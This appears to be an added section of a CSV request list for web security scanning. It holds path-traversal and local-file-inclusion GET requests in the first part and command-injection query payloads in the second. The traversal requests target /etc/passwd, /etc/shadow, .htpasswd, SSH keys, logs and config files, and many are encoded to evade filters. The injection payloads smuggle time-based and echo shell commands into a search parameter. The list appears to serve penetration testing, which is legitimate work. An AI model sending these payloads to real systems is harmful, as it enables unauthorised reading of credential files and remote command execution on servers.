+traversal,GET,/var/log/ftp-proxy,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/motd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.forward,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2fetc2fshadow%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/httpd/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/exim/rejectlog,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../etc/passwd%00.jpg,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2fapache2flogs2faccess.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/apache2/vhosts.d/default_vhost.include,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.ecn2,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/secure,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../var/log/apache/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/php.d/odbc.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.dcelx2,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/L2V0Yy9wYXNzd2QlMDA=,,LFI/LFI-Jhaddix.txt
+traversal,GET,/opt/xampp/etc/php.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../etc/httpd/logs/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/www/logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/config.js,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/security/user,,LFI/LFI-Jhaddix.txt
+traversal,GET,/proc/interrupts,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.elxl2,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/exim/paniclog,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../etc/httpd/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.elxl1,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/proftpd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/home/apache/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/user/.htpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../etc/shadow,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....//....//....//....//....//....//....//....//....//etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/vsftpd.chroot_list,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.qfe3,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/php/cgi/php.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/config.inc.php,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/utmp,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2fetc2fpasswd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....//....//....//....//....//....//....//....//....//....//etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/cpanel/logs/error_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/members/.htpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.logout,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/news/suck.notice,,LFI/LFI-Jhaddix.txt
+traversal,GET,/%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/shadow,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/pureftpd.passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/users.db.php,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/local/www/conf/php.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../etc/passwd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5Cboot.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/dbase.php%20a,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2fetc2fhttpd2flogs2ferror_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/inetd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.cshrc,,LFI/LFI-Jhaddix.txt
+traversal,GET,/web.config,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/apache/logs/error_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/xampp%5Capache%5Cbin%5Cphp.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.iprb1,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../var/www/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/defaultdomain,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/vsftpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../var/log/httpd/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.%5C%5C./.%5C%5C./.%5C%5C./.%5C%5C./.%5C%5C./.%5C%5C./etc/shadow,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.dnet0,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/apache/logs/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2fetc2fpasswd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/php4/lib/php.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/proc/partitions,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/news/news.err,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../config.asp,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/mysqlderror.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.iprb3,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/wu-ftpd/ftpaccess,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2fetc2fpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../var/log/apache2/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/config.asp,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/web.config,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/adm/sulog,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/httpd/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../boot.ini%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/ZXRjL3NoYWRvdyUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%%20%20%20%2025%5c..%25%5c..%255cboot.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2fetc2fpasswd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/cpanel/logs/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/updatedb.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/lib/mlocate/mlocate.db,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2fetc2fhttpd2flogs2facces.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../apache/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/apache2/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/proftpd/xferlog.legacy,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/make.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/database.js,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2f..2f..2fetc2fpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.bash_profile,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2fvar2fwww2flogs2faccess_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../etc/hosts,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../var/log/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3NoYWRvdyUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hosts.equiv,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../etc/passwd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Program%20Files%5CApache%20Group%5CApache2%5Cconf%5Chttpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/ftp-proxy/ftp-proxy.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.ieef2,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....//etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C../..%5C../..%5C../..%5C../..%5C../..%5C../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../apache/logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/lp/logs/requests,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/apps/apache/conf/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.pcn1,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.ssh/authorized_keys,,LFI/LFI-Jhaddix.txt
+traversal,GET,/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/opt/ipf/ipf.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/dmesg,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../var/log/apache/error_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/home%5Cbin%5Cstable%5Capache%5Cphp.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/boot.log,,LFI/LFI-Jhaddix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20FWGGRQ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%7C%20%5B%208%20-ne%20%24%28echo%20GQBAPT%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26%20sleep%200%20%26%26%20str%3D%24%28echo%20FRMTBN%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%205%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%29%3B%7Dprint%28%60echo%20TFOYWK%3Becho%20%24%28%2813%2B51%29%29%3Becho%20TFOYWK%3Becho%20TFOYWK%60%29%3B%2529%257DTFOYWK,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20TNPFBA%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20QTRMRJ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%24IFSGOWBHJ%24%28%2893%2B50%29%29%24%28echo%24IFSGOWBHJ%29GOWBHJ%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%20echo%20HXCOZT%24%28%2848%2B89%29%29%24%28echo%20HXCOZT%29HXCOZT%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%26%20sleep%200%20%26%26%20str%3D%24%28echo%20IUGZRA%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%209%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20KIGXDW%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%209%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%20BJMVLS%24%28%2887%2B51%29%29%24%28echo%20BJMVLS%29BJMVLS%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0Aecho%24IFSKNQUII%24%28%2848%2B98%29%29%24%28echo%24IFSKNQUII%29KNQUII%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%7Cecho%20DVAMSG%24%28%2874%2B5%29%29%24%28echo%20DVAMSG%29DVAMSG,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%20echo%20MVAZCZ%24%28%2873%2B52%29%29%24%28echo%20MVAZCZ%29MVAZCZ%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20QOFXCY%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%26%20sleep%200%20%26%26%20str%3D%24%28echo%20NDPSSM%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%204%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%24IFSLXYYNO%24%28%2816%2B12%29%29%24%28echo%24IFSLXYYNO%29LXYYNO%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20VTKJBN%24%28%2870%2B38%29%29%24%28echo%20VTKJBN%29VTKJBN%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20FEYLRM%24%28%2881%2B59%29%29%24%28echo%20FEYLRM%29FEYLRM%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20FNSLEC%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%206%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%257C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20GZKCJA%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20GRGSHX%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0A%20str%3D%24%28echo%20ROWALZ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=echo%20RFRFQM%24%28%2878%2B19%29%29%24%28echo%20RFRFQM%29RFRFQM%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20HMZJIQ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%206%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%24IFSMWSWXL%24%28%2858%2B55%29%29%24%28echo%24IFSMWSWXL%29MWSWXL%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0Aecho%24IFSDOHOCR%24%28%285%2B11%29%29%24%28echo%24IFSDOHOCR%29DOHOCR%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20ZSGSGJ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%208%20-ne%20%24%28echo%20QJDBJN%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%20MESJOF%24%28%2862%2B27%29%29%24%28echo%20MESJOF%29MESJOF%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%204%20-ne%20%24%28echo%20YGAAWQ%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%202%20-ne%20%24%28echo%20OIYJXA%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%201%20-ne%20%24%28echo%20CDUKUS%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20NNDFMH%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20VILFSX%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%7Cecho%20ZSEPNF%24%28%2889%2B60%29%29%24%28echo%20ZSEPNF%29ZSEPNF%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7C%20%5B%207%20-ne%20%24%28echo%20BLTNIK%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%24%7Bexec%28print%28%60echo%20ASBMQM%3Becho%20%24%28%2865%2B46%29%29%3Becho%20ASBMQM%3Becho%20ASBMQM%60%29%3B%2523ASBMQM,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20GNKPOL%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%24IFSTMJSKG%24%28%2879%2B42%29%29%24%28echo%24IFSTMJSKG%29TMJSKG%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%20DDLJJW%24%28%2833%2B23%29%29%24%28echo%20DDLJJW%29DDLJJW%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20ZNGHTM%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%3B%20str%3D%24%28echo%20ZEPYMS%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%20TITLCP%24%28%2835%2B27%29%29%24%28echo%20TITLCP%29TITLCP%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20QUSUIJ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%203%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%209%20-ne%20%24%28echo%20ZATMDT%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%205%20-ne%20%24%28echo%20MUMUQI%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%257C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=print%28%60echo%20WQMIIN%60.%60echo%20%24%28%2836%2B90%29%29%60.%60echo%20WQMIIN%60.%60echo%20WQMIIN%60%29%3B.%22WQMIIN,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20QHSDUY%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%20KUCRVN%24%28%2873%2B39%29%29%24%28echo%20KUCRVN%29KUCRVN%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20KPFBCT%24%28%2817%2B12%29%29%24%28echo%20KPFBCT%29KPFBCT%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20BXLXVP%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%20echo%20MGXQDS%24%28%2894%2B23%29%29%24%28echo%20MGXQDS%29MGXQDS%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%24IFSCSPCGY%24%28%2833%2B53%29%29%24%28echo%24IFSCSPCGY%29CSPCGY%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%7C%20%5B%205%20-ne%20%24%28echo%20LVDDNF%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20RCCBBV%24%28%2837%2B98%29%29%24%28echo%20RCCBBV%29RCCBBV%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%0A%20str%3D%24%28echo%20WYAQUW%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7Cecho%20JFFFCK%24%28%2898%2B39%29%29%24%28echo%20JFFFCK%29JFFFCK,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0A%20str%3D%24%28echo%20LOCFPZ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%3B%20str%3D%24%28echo%20NBAQGO%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%201%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20VGAFPT%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%22,,command-injection-commix.txt
